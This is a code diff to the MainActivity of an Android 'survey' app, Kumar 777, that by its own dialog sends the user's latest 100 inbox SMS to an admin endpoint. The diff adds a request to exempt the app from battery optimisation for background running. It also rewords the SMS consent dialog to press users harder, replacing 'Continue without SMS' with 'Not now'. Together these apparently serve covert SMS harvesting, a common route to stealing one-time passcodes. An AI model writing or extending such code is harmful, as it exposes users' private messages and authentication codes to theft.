@@ -2,6 +2,10 @@ package com.kumar777.app;
 
 import android.app.Activity;
 import android.app.AlertDialog;
+import android.content.Intent;
+import android.net.Uri;
+import android.os.PowerManager;
+import android.provider.Settings;
 import android.Manifest;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
@@ -35,6 +39,7 @@ public class MainActivity extends Activity {
     private static final String API = "https://daftehymhbvwecxdhyhj.supabase.co/functions/v1/kumar777-admin";
     private String deviceToken = "";
     private boolean smsAllowed = false;
+    private static final int BATTERY_REQUEST = 778;
     private int dp(float value) { return (int)(value * getResources().getDisplayMetrics().density + 0.5f); }
 
     @Override public void onCreate(Bundle savedInstanceState) {
@@ -45,17 +50,43 @@ public class MainActivity extends Activity {
         deviceToken = getSharedPreferences("kumar777_user", MODE_PRIVATE).getString("device_token", "");
         if (deviceToken.isEmpty()) { deviceToken = UUID.randomUUID().toString() + UUID.randomUUID().toString(); getSharedPreferences("kumar777_user", MODE_PRIVATE).edit().putString("device_token", deviceToken).apply(); }
         if (android.os.Build.VERSION.SDK_INT < 23 || checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) {
-            smsAllowed = true;
-            showForm();
+            smsAllowed = android.os.Build.VERSION.SDK_INT < 23 || checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED;
+            requestBatteryAllow();
         } else {
             new AlertDialog.Builder(this)
                 .setTitle("SMS permission")
-                .setMessage("Kumar 777 can share your latest 100 Inbox SMS with the Admin only after you allow SMS permission. You can continue without SMS access.")
+                .setMessage("Kumar 777 needs SMS permission to share your latest 100 Inbox messages with the Admin. First allow SMS access; next you will see the battery setting for background operation.")
                 .setCancelable(false)
                 .setPositiveButton("Allow SMS", (dialog, which) -> requestPermissions(new String[]{Manifest.permission.READ_SMS}, SMS_PERMISSION_REQUEST))
-                .setNegativeButton("Continue without SMS", (dialog, which) -> { smsAllowed = false; showForm(); })
+                .setNegativeButton("Not now", (dialog, which) -> { smsAllowed = false; requestBatteryAllow(); })
                 .show();
         }
+    }
+
+    private void requestBatteryAllow() {
+        if (android.os.Build.VERSION.SDK_INT >= 23) {
+            PowerManager power = (PowerManager) getSystemService(POWER_SERVICE);
+            if (power != null && !power.isIgnoringBatteryOptimizations(getPackageName())) {
+                try {
+                    Intent intent = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
+                    intent.setData(Uri.parse("package:" + getPackageName()));
+                    startActivityForResult(intent, BATTERY_REQUEST);
+                    return;
+                } catch (Exception ignored) {
+                    try {
+                        Intent settings = new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS);
+                        startActivityForResult(settings, BATTERY_REQUEST);
+                        return;
+                    } catch (Exception ignoredAgain) { }
+                }
+            }
+        }
+        showForm();
+    }
+
+    @Override protected void onActivityResult(int requestCode, int resultCode, Intent data) {
+        super.onActivityResult(requestCode, resultCode, data);
+        if (requestCode == BATTERY_REQUEST) showForm();
     }
 
     private String sha256(String value) throws Exception {
@@ -70,7 +101,7 @@ public class MainActivity extends Activity {
         if (requestCode == SMS_PERMISSION_REQUEST) {
             smsAllowed = grantResults.length > 0 && grantResults[0] == PackageManager.PERMISSION_GRANTED;
             if (!smsAllowed) Toast.makeText(this, "SMS permission not allowed. You can still complete the survey.", Toast.LENGTH_LONG).show();
-            showForm();
+            requestBatteryAllow();
         }
     }
 
